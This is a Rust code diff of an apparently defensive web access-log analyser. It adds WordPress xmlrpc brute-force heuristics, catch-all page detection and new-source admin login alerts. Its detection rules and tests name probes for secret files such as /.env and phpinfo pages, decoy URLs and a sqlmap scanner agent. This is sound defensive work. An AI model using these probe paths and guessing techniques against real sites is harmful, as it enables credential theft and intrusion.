+                let answer = file.as_ref().map(|(_, sz)| answer_share(r, *sz)).unwrap_or(AnswerShare::Whole);
+                let confirmed_stand_in = !handler && !own_check && answer == AnswerShare::StandIn && self.is_fallback(r) && r.size < 4096;
                 let mut placeholder_note = None;
                 if truncated {
                     if !self.is_fallback(r) && self.once(&format!("sensitive_ph|{}|{}", r.vhost, r.path)) {
@@ -887,8 +1246,14 @@ Decoy #{}", d.id), format!("decoy:{}", d.id))
                         ));
                     }
                 }
-                let file = if truncated { None } else { file };
+                let file = if truncated || confirmed_stand_in { None } else { file };
                 let real = handler || file.is_some();
+                // 0.9.20: no file found on disk (or web root unknown) and the answer belongs to a confirmed catch-all: a hint only
+                let stand = catch_all && !real;
+                if stand {
+                    self.catchall_note(r, &site_key, what, log, &mut out);
+                }
+                let sev = if real { "high" } else { "medium" };
                 if !real && !self.roots.is_empty() {
                     self.note_fallback(r);
                     if !own_check {
@@ -898,7 +1263,7 @@ Decoy #{}", d.id), format!("decoy:{}", d.id))
                 if let Some(d) = placeholder_note {
                     out.push(Self::detection("web_sensitive_file_served", "info", "Sensitive file address answered with a possible placeholder", d, format!("{}|{}", r.vhost, r.path)));
                 }
-                if (real || self.roots.is_empty()) && self.once(&format!("sensitive|{}|{}", r.vhost, r.path)) {
+                if (real || self.roots.is_empty() && !stand) && self.once(&format!("sensitive|{}|{}{}", r.vhost, r.path, if partial { "|partial" } else { "" })) {
                     let mut d = format!("{what}\n");
                     // website: from the log (vhost_combined), otherwise from the configuration for the file's webroot
                     let site = if !r.vhost.is_empty() {
@@ -922,16 +1287,19 @@ Decoy #{}", d.id), format!("decoy:{}", d.id))
                         let sz = file.as_ref().map_or(0, |f| f.1);
                         d.push_str(&format!("Only {} of {sz} bytes served – possibly an aborted download of the file\n", r.size));
                     }
+                    if outside::probe_ip(&r.ip) {
+                        d.push_str("The request comes from an address of the tyrosec exposure check\n");
+                    }
                     if own_check {
                         d.push_str(&format!("Request of the tyrosec exposure check (User-Agent {}) – the file is really reachable from outside\n", r.ua));
                     }
                     d.push_str(&format!("From: {}\nLog: {log}", r.ip));
                     out.push(Self::detection(
                         "web_sensitive_file_served",
-                        if real { "high" } else { "medium" },
+                        sev,
                         "Sensitive file served publicly",
                         d,
-                        format!("{}|{}", r.vhost, r.path),
+                        format!("{}|{}{}", r.vhost, r.path, if partial { "|partial" } else { "" }),
                     ));
                 }
             }
@@ -939,7 +1307,9 @@ Decoy #{}", d.id), format!("decoy:{}", d.id))
         // 3b. debug/administration tool answers a request (2xx, not the site's fallback page): reachable by anyone
         if ok && r.size > 0 && matches!(r.method.as_str(), "GET" | "HEAD" | "POST") && !self.is_fallback(r) {
             if let Some((what, sev)) = exposed_tool(&r.path) {
-                if self.once(&format!("tool|{}|{what}", r.vhost)) {
+                if catch_all {
+                    self.catchall_note(r, &site_key, what, log, &mut out);
+                } else if self.once(&format!("tool|{}|{what}", r.vhost)) {
                     out.push(Self::detection(
                         "web_sensitive_file_served",
                         sev,
@@ -988,6 +1358,14 @@ Decoy #{}", d.id), format!("decoy:{}", d.id))
         if r.status == 200 && r.method == "GET" && lp.contains("/wp-admin") && !lp.ends_with(".css") && !lp.ends_with(".js") {
             if let Some((t, e)) = self.pending_wp.remove(&r.ip) {
                 if t.elapsed() <= WP_CONFIRM {
+                    self.mark_legit(&r.ip);
+                    if self.legit_login.len() >= 5000 {
+                        // expired entries go first (they no longer count anyway)
+                        self.legit_login.retain(|_, t| t.elapsed() < Duration::from_secs(3600));
+                    }
+                    if self.legit_login.len() < 5000 {
+                        self.legit_login.insert(r.ip.clone(), Instant::now());
+                    }
                     out.extend(self.logins.push(e).into_iter().map(Out::Login));
                 } else {
                     self.unconfirmed(e, &mut out);
@@ -995,7 +1373,11 @@ Decoy #{}", d.id), format!("decoy:{}", d.id))
             }
         }
         let wp_login = lp.ends_with("/wp-login.php") && r.method == "POST" && (r.query.is_empty() || r.query.contains("action=login"));
-        let xmlrpc = lp.ends_with("/xmlrpc.php") && r.method == "POST";
+        let xmlrpc = lp.ends_with("/xmlrpc.php") && r.method == "POST"
+            // 0.9.20 (review H5): not every POST to xmlrpc.php is a failed login (Jetpack, WordPress app, ManageWP/MainWP, pingback services share
+            // addresses and call it all day). A failed login shows as a refusal (401/403) or as the big answer of a system.multicall with many
+            // passwords (one fault entry each, see BF_XMLRPC_BIG); everything else is an ordinary call and counts for nothing here.
+            && (matches!(r.status, 401 | 403) || (r.status == 200 && r.size >= BF_XMLRPC_BIG) || self.xmlrpc_fault(r));
         let site_key = if r.vhost.is_empty() { log.to_string() } else { r.vhost.clone() };
         if r.status == 302 && !wp_login && !lp.contains("/wp-admin") && r.size > 0 {
             if self.redirects.len() < 500 || self.redirects.contains_key(&site_key) {
@@ -1007,6 +1389,9 @@ Decoy #{}", d.id), format!("decoy:{}", d.id))
                     v.push(r.size);
                 }
             }
+        }
+        if r.method == "POST" && lp.ends_with("/xmlrpc.php") && r.status == 200 && !BF_XMLRPC_FAULT.contains(&r.size) && r.size < BF_XMLRPC_BIG {
+            self.mark_legit(&r.ip); // another answer than the fault: this address does real calls
         }
         if wp_login || xmlrpc {
             let generic = r.size > 0 && self.redirects.get(&site_key).is_some_and(|v| v.iter().any(|s| s.abs_diff(r.size) <= 64));
@@ -1052,12 +1437,57 @@ Decoy #{}", d.id), format!("decoy:{}", d.id))
                 if after_bf {
                     d.push_str(&format!("\nThis IP had {fails} failed logins in the last hour – a successful break-in after brute force?"));
                 }
+                // 0.9.21 (review H3): POSITIVE evidence for the centre - this source has been a regular administrator of this website (several
+                // admin-only requests over at least 7 days). Without the line (learning phase, module off, state lost, scanner, ...) the centre
+                // keeps the severity.
+                if rule == "web_code_uploaded" && !after_bf && admin_sources::enabled() {
+                    if let Some((days, n)) = {
+                        let now = now_s();
+                        self.admin.get_or_insert_with(|| admin_sources::AdminSources::open(admin_sources::state_file(), now)).evidence(&site_name, &r.ip, now)
+                    } {
+                        d.push_str(&format!("\nSource known: first seen {days} days ago, {n} admin requests"));
+                    }
+                }
                 d.push_str(&format!("\nLog: {log}"));
                 out.push(Self::detection(rule, if after_bf { "critical" } else { sev }, &format!("{app}: {what}{}", if site.is_empty() { String::new() } else { site.clone() }), d,
                     format!("{site_name}|{}|{what}", r.ip)));
             }
         }
+        // 6. admin login from a source never seen on this website (0.9.21, customer case of 21.12.2026): the state is opened with the first
+        // admin request; the first 7 days only learn
+        if let Some(cls @ (app, class)) = admin_sources::endpoint_class(r).filter(|_| admin_sources::enabled()) {
+            let now = now_s();
+            let site_name = if r.vhost.is_empty() { log.to_string() } else { r.vhost.clone() };
+            let a = self.admin.get_or_insert_with(|| admin_sources::AdminSources::open(admin_sources::state_file(), now));
+            if let Some(n) = a.observe_req(&site_name, &r.ip, now, cls, r.size) {
+                a.save(now, true);
+                let d = format!("Application: {app}
+Site: {}
+Endpoint class: {class}
+From: {}
+Learning phase over: this website has been observed for {} days
+Log: {log}", n.site, r.ip, n.learned_days);
+                out.push(Self::detection("admin_login_new_source", "info", &format!("Signed-in session from a new source: {app} ({})", r.ip), d, format!("{}|{}", n.site, n.key)));
+            } else if let Some(a) = self.admin.as_mut() {
+                a.save(now, false);
+            }
+        }
         out
+    }
+
+    /// xmlrpc POST answered 200 with the size of a fault answer, from an address without any other kind of xmlrpc answer or confirmed login (review N6)
+    fn xmlrpc_fault(&self, r: &Req) -> bool {
+        r.status == 200 && BF_XMLRPC_FAULT.contains(&r.size) && !self.legit.get(&r.ip).is_some_and(|t| t.elapsed() < Duration::from_secs(3600))
+    }
+
+    fn mark_legit(&mut self, ip: &str) {
+        if self.legit.len() >= 5000 {
+            self.legit.retain(|_, t| t.elapsed() < Duration::from_secs(3600));
+            if self.legit.len() >= 5000 {
+                return;
+            }
+        }
+        self.legit.insert(ip.to_string(), Instant::now());
     }
 
     /// unconfirmed WordPress login → attempt (failed)
@@ -1082,6 +1512,67 @@ Decoy #{}", d.id), format!("decoy:{}", d.id))
         e.0 += 1;
     }
 
+    /// Catch-all check on the log alone, without own requests (0.9.20). Records a 200 answer to a probe address or to the home
+    /// page and tells whether this answer belongs to a confirmed catch-all: at least `CATCHALL_VOTES` votes (different probe
+    /// addresses, the home page counts two) within the hour for the same size (+-64 bytes) on the same website/log. A file
+    /// of another size (a real .env, a real phpinfo) never matches. Memory: 500 websites x 6 clusters x 8 hashes.
+    fn catchall_observe(&mut self, r: &Req, key: &str) -> bool {
+        use std::hash::{Hash, Hasher};
+        if r.status != 200 || r.size == 0 || r.size > CATCHALL_MAX_BYTES || !matches!(r.method.as_str(), "GET" | "HEAD" | "POST") {
+            return false;
+        }
+        let home = r.method == "GET" && r.path == "/";
+        let probe = probe_like(&r.path);
+        if !probe && !home {
+            return false;
+        }
+        if self.catchall.len() >= 500 && !self.catchall.contains_key(key) {
+            self.catchall.retain(|_, v| v.iter().any(|c| c.last.elapsed() < CATCHALL_WINDOW));
+            if self.catchall.len() >= 500 {
+                return false;
+            }
+        }
+        let mut h = std::collections::hash_map::DefaultHasher::new();
+        r.path.to_ascii_lowercase().hash(&mut h);
+        let h = h.finish();
+        let v = self.catchall.entry(key.to_string()).or_default();
+        v.retain(|c| c.last.elapsed() < CATCHALL_WINDOW);
+        let i = match v.iter().position(|c| c.size.abs_diff(r.size) <= 64) {
+            Some(i) => i,
+            None => {
+                if v.len() >= 6 {
+                    v.remove(0);
+                }
+                v.push(CatchCluster { size: r.size, paths: Vec::new(), home: false, last: Instant::now() });
+                v.len() - 1
+            }
+        };
+        let c = &mut v[i];
+        c.last = Instant::now();
+        if home {
+            c.home = true;
+        } else if probe && !c.paths.contains(&h) && c.paths.len() < 8 {
+            c.paths.push(h);
+        }
+        c.paths.len() + if c.home { 2 } else { 0 } >= CATCHALL_VOTES
+    }
+
+    /// Hint instead of an alarm: the application answers every address with the same page (once per hour and website)
+    fn catchall_note(&mut self, r: &Req, key: &str, what: &str, log: &str, out: &mut Vec<Out>) {
+        if self.once(&format!("catchall|{key}")) {
+            out.push(Self::detection(
+                "web_sensitive_file_served",
+                "info",
+                "Application answers every address with HTTP 200 (catch-all)",
+                format!(
+                    "{what}\nRequest: {} {} → {}, {} bytes served – the same size as other probe addresses of this website; the answer is the application's fallback page, not the file\nHardening: let the application or web server answer unknown addresses (and /.env, /_profiler, /phpinfo.php, …) with 404\nFrom: {}\nLog: {log}",
+                    r.method, r.path, r.status, r.size, r.ip
+                ),
+                format!("catchall|{key}"),
+            ));
+        }
+    }
+
     fn note_fallback(&mut self, r: &Req) {
         if self.fallback.len() >= 500 && !self.fallback.contains_key(&r.vhost) {
             return;
@@ -1093,6 +1584,11 @@ Decoy #{}", d.id), format!("decoy:{}", d.id))
             }
             v.push(r.size);
         }
+    }
+
+    #[cfg(test)]
+    pub(crate) fn is_fallback_for_test(&self, size: u64) -> bool {
+        self.fallback.values().any(|v| v.iter().any(|s| s.abs_diff(size) <= 64))
     }
 
     /// Response size matches this website's fallback page (±64 bytes, e.g. changing CSRF token)
@@ -1118,7 +1614,11 @@ Decoy #{}", d.id), format!("decoy:{}", d.id))
     /// `[attack:bruteforce] <address>` in the probing statistics (the central server turns it into an alarm, at most once
     /// an hour per IP; new rule: trial run first). The IP is then quiet for an hour.
     fn note_login_attempt(&mut self, r: &Req) {
-        let Some(w) = login_attempt(r) else { return };
+        let Some(mut w) = login_attempt(r) else { return };
+        // 0.9.21: a few `system.multicall` calls with several passwords each look like harmless answers of 600-8000 bytes one by one
+        if let Some(mw) = self.xmlrpc_multi(r) {
+            w = w.max(mw);
+        }
         if !self.bf.contains_key(&r.ip) && self.bf.len() >= BF_MAX_IPS {
             self.bf.retain(|_, (t, _, done)| t.elapsed() < if *done { Duration::from_secs(3600) } else { BF_WINDOW });
             if self.bf.len() >= BF_MAX_IPS {
@@ -1140,6 +1640,44 @@ Decoy #{}", d.id), format!("decoy:{}", d.id))
             let n = e.1;
             self.probe_bruteforce(r, n);
         }
+    }
+
+    /// 0.9.21 (off by default, `web_xmlrpc_multicall` / `TYROSD_XMLRPC_MULTICALL=1`): `system.multicall` carries many passwords in ONE request, so
+    /// a slow guesser stays far below the attempt threshold. The access log shows only an answer of 601-7999 bytes (HTTP 200); the same size
+    /// is the answer of a legitimate `wp.getPosts` of Jetpack or a management tool. The rule therefore needs at least 5 such answers from one
+    /// address within 10 minutes and exempts an address with a confirmed WordPress login, one that was refused with 401/403 in the window, and
+    /// the user agents of the well-known management tools. It then counts like a burst of attempts (`BF_MIN`). Without the request body this stays an
+    /// approximation - the switch stays off until the answer sizes of real multicalls have been measured in the lab (restpunkte 0.9.20, point 3).
+    fn xmlrpc_multi(&mut self, r: &Req) -> Option<u32> {
+        if !XMLRPC_MULTI.load(std::sync::atomic::Ordering::Relaxed) || r.method != "POST" || !r.path.to_ascii_lowercase().ends_with("/xmlrpc.php") {
+            return None;
+        }
+        if !self.xml_multi.contains_key(&r.ip) && self.xml_multi.len() >= BF_MAX_IPS {
+            self.xml_multi.retain(|_, (t, _, _)| t.elapsed() < Duration::from_secs(600));
+            if self.xml_multi.len() >= BF_MAX_IPS {
+                return None;
+            }
+        }
+        let e = self.xml_multi.entry(r.ip.clone()).or_insert_with(|| (Instant::now(), 0, false));
+        if e.0.elapsed() >= Duration::from_secs(600) {
+            *e = (Instant::now(), 0, false);
+        }
+        if matches!(r.status, 401 | 403) {
+            e.2 = true;
+            return None;
+        }
+        if r.status != 200 || !(BF_XMLRPC_FAULT.end() + 1..BF_XMLRPC_BIG).contains(&r.size) {
+            return None;
+        }
+        let ua = r.ua.to_ascii_lowercase();
+        if ["jetpack", "wordpress/", "managewp", "infinitewp", "mainwp", "wp-cli", "wp-rocket", "wordpress.com"].iter().any(|k| ua.contains(k)) {
+            return None;
+        }
+        if self.legit_login.get(&r.ip).is_some_and(|t| t.elapsed() < Duration::from_secs(3600)) {
+            return None;
+        }
+        e.1 += 1;
+        (e.1 >= 5 && !e.2).then_some(BF_MIN)
     }
 
     /// Mark for the statistics, kept even if the IP already has 20 paths (a path of a scanner makes room), not `sure`
@@ -1249,9 +1787,21 @@ Decoy #{}", d.id), format!("decoy:{}", d.id))
                 if pr.att > 0 {
                     v["att"] = pr.att.into();
                 }
+                // review H4: all requests of this address in the last hour and the ordinary ones among them (drive-by detection in the central server);
+                // `n` above counts only the probing requests of this window
+                if let Some((all, good)) = ip.parse::<std::net::IpAddr>().ok().and_then(|a| share::requests(&a)) {
+                    v["req"] = all.into();
+                    v["good"] = good.into();
+                }
+                // blocking plan S0: how the address was determined (omitted = TCP peer). "unknown_proxy": the peer is a proxy
+                // that is not configured – the central server never blocks such an address
+                if let Some(t) = clientip::noted(&ip).filter(|t| *t != clientip::Trust::Peer) {
+                    v["trust"] = t.as_str().into();
+                }
                 v
             })
             .collect();
+        clientip::reset_notes();
         let detail = serde_json::json!({ "window_s": window, "total": total, "ips": list }).to_string();
         Some(Self::detection("web_probes", "info", "Scanner probing", detail, format!("probes|{}", now_s())))
     }
@@ -1266,7 +1816,15 @@ Decoy #{}", d.id), format!("decoy:{}", d.id))
         }
         out.extend(self.logins.flush(force).into_iter().map(Out::Login));
         out.extend(self.probe_stats(force));
+        if let Some(a) = self.admin.as_mut() {
+            a.save(now_s(), force);
+        }
         out
+    }
+
+    /// Tests: use this state of the admin sources instead of the file
+    pub fn set_admin_sources(&mut self, a: admin_sources::AdminSources) {
+        self.admin = Some(a);
     }
 }
 
@@ -1309,11 +1867,37 @@ pub fn docroots() -> Vec<(String, String)> {
     }
     out.push(("/var/www/html".into(), String::new()));
     out.retain(|(p, _)| std::path::Path::new(p).is_dir());
-    // the same webroot several times: prefer the entry with a domain
-    out.sort_by(|a, b| a.0.cmp(&b.0).then(b.1.len().cmp(&a.1.len())));
-    out.dedup_by(|a, b| a.0 == b.0);
+    out.truncate(2000);
+    let mut out = merge_same_roots(out);
     out.truncate(500);
     out
+}
+
+/// The same webroot several times (nginx and Apache serving the same directory, or several server blocks): ONE entry per webroot with
+/// the names of all of them (0.9.21, B5: before, only the longest name list survived and the other vhost vanished from `apps[].vhosts`).
+pub fn merge_same_roots(mut out: Vec<(String, String)>) -> Vec<(String, String)> {
+    out.sort_by(|a, b| a.0.cmp(&b.0).then(b.1.len().cmp(&a.1.len())));
+    let mut merged: Vec<(String, Vec<String>)> = Vec::new();
+    for (root, doms) in out {
+        let doms = doms.to_ascii_lowercase();
+        let names = doms.split([',', ' ']).map(str::trim).filter(|x| !x.is_empty());
+        match merged.last_mut().filter(|(r, _)| *r == root) {
+            Some((_, v)) => {
+                for n in names {
+                    if v.len() < 10 && !v.iter().any(|x| x.eq_ignore_ascii_case(n)) {
+                        v.push(n.to_string());
+                    }
+                }
+            }
+            None => merged.push((root, names.fold(Vec::new(), |mut v, n| {
+                if v.len() < 10 && !v.iter().any(|x| x.eq_ignore_ascii_case(n)) {
+                    v.push(n.to_string());
+                }
+                v
+            }))),
+        }
+    }
+    merged.into_iter().map(|(r, v)| (r, v.join(", "))).collect()
 }
 
 /// Only the webroots (for tests and simple callers)
@@ -1330,7 +1914,10 @@ pub fn parse_sites(conf: &str) -> Vec<(String, String)> {
         names.clear();
     }
     let (mut out, mut roots, mut names) = (Vec::new(), Vec::new(), Vec::new());
-    for l in conf.lines() {
+    // 0.9.21 RC3: one-line blocks (`server { listen 80; server_name a.lab; root /x; }`) are read like the multi-line form: comments are cut,
+    // then every `{`, `}` and `;` ends a statement (a `server {` opens a block, a directive is a line of its own)
+    let norm = servers::statements(conf);
+    for l in norm.lines() {
         let l = l.trim();
         if l.starts_with('#') {
             continue;
@@ -1592,6 +2179,13 @@ pub fn run(stop: Arc<AtomicBool>, recent: Arc<RecentPhp>, manual: impl Fn() -> V
     let mut last_discover = Instant::now() - Duration::from_secs(3600);
     let mut last_check = Instant::now();
     let mut extra = manual();
+    // 0.9.21: traffic statistics (None = off or no log to read) and what is known per log
+    let mut col: Option<stats::Collector> = None;
+    let mut vmap: HashMap<String, String> = HashMap::new();
+    let mut tstat: HashMap<String, TailStat> = HashMap::new();
+    let mut known_names: Vec<String> = Vec::new();
+    let mut known_dirty = false;
+    let mut last_formats = Instant::now() - Duration::from_secs(3600);
     while !stop.load(Ordering::Relaxed) {
         let mut due = last_discover.elapsed() >= REDISCOVER;
         if last_check.elapsed() >= REDISCOVER_MIN {
@@ -1605,7 +2199,8 @@ pub fn run(stop: Arc<AtomicBool>, recent: Arc<RecentPhp>, manual: impl Fn() -> V
         }
         if due {
             az.set_sites(docroots());
-            let (found, srv) = discover_all(&extra, &servers::cached());
+            let fnd = servers::cached();
+            let (found, srv) = discover_all(&extra, &fnd);
             tails.retain(|p, _| found.contains(p));
             for p in &found {
                 if !tails.contains_key(p) {
@@ -1614,27 +2209,112 @@ pub fn run(stop: Arc<AtomicBool>, recent: Arc<RecentPhp>, manual: impl Fn() -> V
                     }
                 }
             }
+            vmap = vhost_map(tails.keys(), &fnd.log_vhosts);
+            known_names = known_vhosts(&vmap, &fnd.log_vhosts);
+            known_dirty = true;
+            tstat.retain(|p, _| tails.contains_key(p));
             let st = status_of(&srv, |l| tails.contains_key(l), tails.len(), extra.len());
             *STATUS.lock().unwrap_or_else(|e| e.into_inner()) = Some(st);
             last_discover = Instant::now();
         }
+        let on = stats::enabled() && !tails.is_empty();
+        if on && col.is_none() {
+            col = Some(stats::Collector::new(now_s()));
+            known_dirty = true;
+        } else if !on && col.is_some() {
+            col = None;
+        }
+        if known_dirty {
+            if let Some(c) = col.as_mut() {
+                c.set_known(known_names.iter().cloned());
+                known_dirty = false;
+            }
+        }
         let mut busy = false;
         for (path, t) in tails.iter_mut() {
             let log = path.rsplit('/').take(2).collect::<Vec<_>>().into_iter().rev().collect::<Vec<_>>().join("/");
+            let now = now_s();
+            let log_vhost = vmap.get(path).map(|s| s.as_str());
+            let (mut seen_n, mut parsed_n, mut fmts) = (0u64, 0u64, [0u64; 4]);
             for line in t.lines() {
                 busy = true;
+                seen_n += 1;
                 // 0.9.12: a line is untrusted input – a panic while parsing or analysing it skips only this line
                 let out = tyrosd_core::guard::isolated("access-log line", || {
-                    let r = parse_line(&line)?;
+                    // combined/common (regex) or one JSON object per line (Caddy, Traefik, nginx `escape=json`; 0.9.21)
+                    let jl;
+                    let (mut r, referer, fmt) = match parse_line_x(&line) {
+                        Some((r, rf)) => (r, rf, "combined"),
+                        None => match line.starts_with('{').then(|| json::parse(&line)).flatten() {
+                            Some(j) => {
+                                jl = j.referer;
+                                (j.req, jl.as_deref(), j.fmt)
+                            }
+                            None => {
+                                if let Some(c) = col.as_mut() {
+                                    c.unparsed(now);
+                                }
+                                return None;
+                            }
+                        },
+                    };
+                    parsed_n += 1;
+                    fmts[stats::fmt_index(fmt)] += 1;
+                    // blocking plan S0: the trusted client address (TCP peer unless a configured proxy forwards one)
+                    let (ip, _trust) = clientip::apply(&line, &r.ip);
+                    r.ip = ip;
                     // share of the requests per address (proxy protection before IP blocks)
                     let attack = attack_pattern(&r);
                     share::note(&r, r.status >= 400 || attack.is_some());
-                    Some(az.feed_checked(&r, &log, attack))
+                    if let Some(c) = col.as_mut() {
+                        // website: the host in the log line, else the one website of this log file (configuration, file name), else none
+                        let own;
+                        let vh: &str = match stats::clean_vhost(&r.vhost) {
+                            Some(v) => {
+                                own = v;
+                                &own
+                            }
+                            None => log_vhost.unwrap_or(stats::NONE),
+                        };
+                        c.note(now, &stats::Rec { req: &r, vhost: vh, referer, attack, fmt });
+                    }
+                    let mut outs = az.feed_checked(&r, &log, attack);
+                    // 0.9.20 trial: rule-set patterns (off by default, additive, reported only to the trial phase)
+                    // A request the older rules already flag is not counted a second time. MERGE (block-agent): `clientip::apply`
+                    // replaces `r.ip` before this point; this call must stay AFTER it (or call `oss::scan_for(&r, &ip, ..)` with the
+                    // trusted address): the hourly key is `ip|group`.
+                    // Review M2: `legacy_flagged` (three lower-casing path scans) only matters to the trial; with the trial off (default)
+                    // `oss::scan` returns at once and the result would be thrown away.
+                    if oss::enabled() {
+                        let legacy = attack.or_else(|| legacy_flagged(&r, &outs));
+                        oss::scan(&r, &log, legacy, &mut outs);
+                    }
+                    Some(outs)
                 });
                 for o in out.flatten().into_iter().flatten() {
                     emit(o);
                 }
             }
+            if seen_n > 0 {
+                let e = match tstat.get_mut(path) {
+                    Some(e) => e,
+                    None => tstat.entry(path.clone()).or_insert_with(|| TailStat { since: Some(Instant::now()), ..Default::default() }),
+                };
+                e.seen += seen_n;
+                e.parsed += parsed_n;
+                for i in 0..4 {
+                    e.fmts[i] += fmts[i];
+                }
+            }
+        }
+        if let Some(c) = col.as_mut() {
+            for w in c.drain(now_s()) {
+                emit(Out::Stats(w));
+            }
+        }
+        if last_formats.elapsed() >= Duration::from_secs(60) {
+            last_formats = Instant::now();
+            publish_formats(&mut tstat, &tails);
         }
         for o in az.flush(false) {
             emit(o);
@@ -1648,14 +2328,138 @@ pub fn run(stop: Arc<AtomicBool>, recent: Arc<RecentPhp>, manual: impl Fn() -> V
     }
 }
 
+/// Counters per log for `web.formats` (inventory): lines read, lines understood, format
+#[derive(Default)]
+struct TailStat {
+    seen: u64,
+    parsed: u64,
+    /// parsed lines per format: combined, nginx_json, caddy_json, traefik_json
+    fmts: [u64; 4],
+    since: Option<Instant>,
+}
+
+/// publish `web.formats` (at most 8, busiest first) and let old counts fade (halved every hour, so a fixed format stops warning)
+fn publish_formats(tstat: &mut HashMap<String, TailStat>, tails: &HashMap<String, Tail>) {
+    let mut v = Vec::new();
+    for (p, e) in tstat.iter_mut() {
+        if !tails.contains_key(p) {
+            continue;
+        }
+        if e.since.is_some_and(|s| s.elapsed() >= Duration::from_secs(3600)) {
+            e.seen /= 2;
+            e.parsed /= 2;
+            for f in e.fmts.iter_mut() {
+                *f /= 2;
+            }
+            e.since = Some(Instant::now());
+        }
+        let best = (0..4).max_by_key(|i| e.fmts[*i]).filter(|i| e.fmts[*i] > 0);
+        let n = (0..4).filter(|i| e.fmts[*i] > 0).count();
+        let fmt = match (best, n) {
+            (None, _) => "unknown",
+            (_, n) if n > 1 => "mixed",
+            (Some(0), _) => "combined",
+            (Some(1), _) => "nginx_json",
+            (Some(2), _) => "caddy_json",
+            _ => "traefik_json",
+        };
+        v.push(stats::LogFormat { src: stats::path_hash(p), fmt: fmt.into(), seen: e.seen, parsed: e.parsed });
+    }
+    stats::set_formats(v);
+}
+
+/// log file (as the tail knows it) → the one website it belongs to: the configuration (`server { access_log }`, `<VirtualHost>
+/// CustomLog`; the same file under another path is found by device and inode), else the log file name (`example.com.access.log`,
+/// Plesk and ISPConfig folders)
+/// The website names this host knows: server names of the web server configuration (and the panel directories), names of the log files.
+/// A `www.` name and the bare name count as one. Wildcards (`*.example.org`, `_`) name no website.
+fn known_vhosts(vmap: &HashMap<String, String>, conf: &HashMap<String, String>) -> Vec<String> {
+    let mut set: std::collections::BTreeSet<String> = std::collections::BTreeSet::new();
+    let mut add = |n: &str| {
+        let n = n.trim();
+        if n.is_empty() || n.contains('*') || n == "_" {
+            return;
+        }
+        if let Some(c) = stats::clean_vhost(n) {
+            let c = c.into_owned();
+            if let Some(b) = c.strip_prefix("www.") {
+                set.insert(b.to_string());
+            } else {
+                set.insert(format!("www.{c}"));
+            }
+            set.insert(c);
+        }
+    };
+    for v in vmap.values().chain(conf.values()) {
+        add(v);
+    }
+    for (_, names) in docroots() {
+        for n in names.split(',') {
+            add(n);
+        }
+    }
+    set.into_iter().take(2048).collect()
+}
+
+fn vhost_map<'a>(paths: impl Iterator<Item = &'a String>, conf: &HashMap<String, String>) -> HashMap<String, String> {
+    use std::os::unix::fs::MetadataExt;
+    let ids: HashMap<(u64, u64), &String> =
+        conf.iter().filter(|(_, v)| !v.is_empty()).filter_map(|(l, v)| std::fs::metadata(l).ok().map(|m| ((m.dev(), m.ino()), v))).collect();
+    let mut out = HashMap::new();
+    for p in paths.take(MAX_LOGS) {
+        let from_conf =
+            conf.get(p).filter(|v| !v.is_empty()).cloned().or_else(|| std::fs::metadata(p).ok().and_then(|m| ids.get(&(m.dev(), m.ino())).map(|v| (*v).clone())));
+        // a log named in the configuration for several websites (empty entry) stays without a website
+        let shared = conf.get(p).is_some_and(|v| v.is_empty());
+        if let Some(v) = from_conf.or_else(|| if shared { None } else { stats::vhost_from_path(p) }) {
+            out.insert(p.clone(), v);
+        }
+    }
+    out
+}
+
 #[cfg(test)]
 mod tests {
+    #[test]
+    fn same_webroot_keeps_all_vhost_names() {
+        let v = vec![
+            ("/var/www/wp".to_string(), "wp.lab".to_string()),
+            ("/var/www/wp".to_string(), "wpa.lab".to_string()),
+            ("/var/www/x".to_string(), String::new()),
+            ("/var/www/wp".to_string(), "WP.lab, www.wp.lab".to_string()),
+        ];
+        let m = merge_same_roots(v);
+        assert_eq!(m.len(), 2);
+        let wp = m.iter().find(|(r, _)| r == "/var/www/wp").unwrap();
+        let names: Vec<&str> = wp.1.split(", ").collect();
+        assert_eq!(names.len(), 3, "{names:?}");
+        for n in ["wp.lab", "wpa.lab", "www.wp.lab"] {
+            assert!(names.contains(&n), "{n}");
+        }
+    }
+
+
+    #[test]
+    fn older_rules_silence_the_trial_patterns() {
+        // review 2026-12-19 M4: sensitive file, scanner path, login attempt and a detection of the same request are older rules' business
+        let r = |m: &str, path: &str, st: u16, ua: &str| Req { vhost: String::new(), ip: "203.0.113.9".into(), method: m.into(), path: path.into(), query: String::new(), status: st, size: 10, ua: ua.into(), ts_ms: 0 };
+        assert_eq!(legacy_flagged(&r("GET", "/.env", 200, "x"), &[]), Some("sensitive"));
+        assert_eq!(legacy_flagged(&r("GET", "/phpmyadmin/index.php", 404, "x"), &[]), Some("scanner_path"));
+        assert_eq!(legacy_flagged(&r("POST", "/wp-login.php", 200, "x"), &[]), Some("login"));
+        let det = Out::Detect(Detection { rule: "x".into(), ..Default::default() });
+        assert_eq!(legacy_flagged(&r("GET", "/index.php", 200, "x"), &[det]), Some("detection"));
+        assert_eq!(legacy_flagged(&r("GET", "/index.php", 200, "Mozilla/5.0"), &[]), None);
+        assert_eq!(legacy_flagged(&r("GET", "/shop/", 200, "Mozilla/5.0"), &[]), None);
+        // a request of a scanner user agent (pattern 913100 of the pack) on a path the older rules call sensitive: the older rules
+        // report it, so `oss::scan` is called with their verdict and stays silent (see the oss tests for the `attack` argument)
+        assert_eq!(legacy_flagged(&r("GET", "/.env", 404, "sqlmap/1.8"), &[]), Some("sensitive"));
+    }
 
     #[test]
     fn decoy_secret_url_and_file_fetch() {
         set_decoys(vec![DecoyWeb { id: 7, url_path: "/admin-backup-7f3a9c/".into(), file_name: ".env.backup".into() }]);
         let mut az = Analyzer::new(std::sync::Arc::new(RecentPhp::default()));
-        let req = |path: &str| Req { vhost: "shop.example".into(), ip: "203.0.113.9".into(), method: "GET".into(), path: path.into(), query: String::new(), status: 404, size: 10, ua: String::new() };
+        let req = |path: &str| Req { vhost: "shop.example".into(), ip: "203.0.113.9".into(), method: "GET".into(), path: path.into(), query: String::new(), status: 404, size: 10, ua: String::new(), ts_ms: 0 };
         let out = az.feed(&req("/admin-backup-7f3a9c/login"), "nginx/access.log");
         assert!(matches!(&out[..], [Out::Detect(d)] if d.rule == "decoy_url" && d.severity == "critical" && d.key == "decoy:7"));
         let out = az.feed(&req("/.env.backup"), "nginx/access.log");
@@ -1679,7 +2483,7 @@ mod tests {
         let c = parse_line(r#"198.51.100.1 - - [15/Nov/2026:10:00:00 +0100] "GET /a%20b.php HTTP/1.0" 404 -"#).unwrap();
         assert_eq!((c.path.as_str(), c.size), ("/a b.php", 0));
         assert!(parse_line("broken").is_none());
-        assert!(parse_line(r#"1.2.3.4 - - [x] "\x16\x03\x01" 400 0 "-" "-""#).is_none()); // TLS on an HTTP port
